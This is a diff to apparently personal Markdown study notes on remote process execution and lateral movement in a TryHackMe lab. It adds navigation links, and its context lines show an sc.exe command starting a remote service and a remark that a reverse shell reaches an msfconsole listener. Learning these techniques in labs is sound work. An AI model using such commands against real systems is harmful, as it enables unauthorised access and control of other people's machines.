@@ -1,4 +1,5 @@
 # 💻 Remote Process Execution & Lateral Movement
+> 🏛️ [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
 
 > **Topic:** Methods for an attacker to spawn a process remotely on a target machine, assuming they have valid credentials. This is a key technique in **Lateral Movement**.
 
@@ -150,3 +151,7 @@ Using the built-in Windows $\text{schtasks}$ utility to create and run tasks on 
     C:\> sc.exe \\thmiis.za.tryhackme.com start THMservice-3249
     ```
     *(A reverse shell should now be received on the $\text{msfconsole}$ listener on port $\text{4444}$)*
+
+---
+> [!INFO] 🗂️ Navigation
+> 🏛️ Home → [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
